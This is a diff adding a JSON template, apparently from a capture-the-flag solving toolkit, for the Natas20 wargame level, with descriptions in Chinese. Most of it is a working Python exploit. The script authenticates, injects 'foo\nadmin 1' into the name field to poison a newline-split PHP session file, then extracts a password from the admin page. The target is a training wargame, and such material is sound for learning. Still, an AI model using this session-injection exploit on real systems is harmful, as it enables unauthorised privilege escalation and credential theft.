@@ -1,0 +1,7 @@
+{
+  "id": "natas-session-poison-exec",
+  "title": "Natas20 会话投毒：name=foo\\nadmin 1 注入 admin 会话",
+  "purpose": "natas20 的 session 文件按换行切分 key/value，把 name 注入换行+admin 1 即可伪造 admin。",
+  "code": "# NATAS_SESSION_POISON_EXEC: session 文件按换行切分，注入 name=foo\\nadmin 1\nimport base64\nimport re\nimport requests\n\nBASE = \"__BASE__\"\nUSER = \"__USER__\"\nPASSWORD = \"__PASSWORD__\"\n\nsession = requests.Session()\nsession.headers.update({\n    \"Authorization\": \"Basic \" + base64.b64encode(f\"{USER}:{PASSWORD}\".encode()).decode()\n})\n\nsession.get(BASE + \"index.php\", timeout=10)   # 建立固定 PHPSESSID\nresp = session.post(BASE + \"index.php\",\n                    data={\"name\": \"foo\\nadmin 1\"}, timeout=10)\nresp2 = session.get(BASE + \"index.php\", timeout=10)\nif \"You are an admin\" in resp2.text:\n    print(\"SID\", session.cookies.get(\"PHPSESSID\"), flush=True)\n    print(\"RESULT:\", re.findall(r\"[A-Za-z0-9]{32}\", resp2.text), flush=True)\n    print(resp2.text, flush=True)\nelse:\n    print(\"NO_ADMIN\", flush=True)\n",
+  "note": "只对 natas20 模式、源码出现 mysess_/session_save_path 时执行一次。"
+}
